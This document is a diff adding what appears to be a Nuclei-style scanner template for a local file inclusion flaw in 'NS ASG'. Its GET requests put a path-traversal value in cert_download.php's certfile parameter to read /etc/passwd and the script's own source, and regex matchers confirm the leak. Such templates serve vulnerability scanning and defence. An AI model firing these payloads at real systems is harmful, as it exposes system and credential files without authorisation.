@@ -1,0 +1,26 @@
+id: nsasg-arbitrary-file-read
+info:
+  name: NS ASG - Local File Inclusion
+  severity: high
+  tags:
+  - nsasg
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/admin/cert_download.php?file=pqpqpqpq.txt&certfile=../../../../../../../../etc/passwd'
+  - '{{BaseURL}}/admin/cert_download.php?file=pqpqpqpq.txt&certfile=cert_download.php'
+  matchers-condition: or
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: body
+    condition: and
+    words:
+    - $certfile
+    - application/pdf
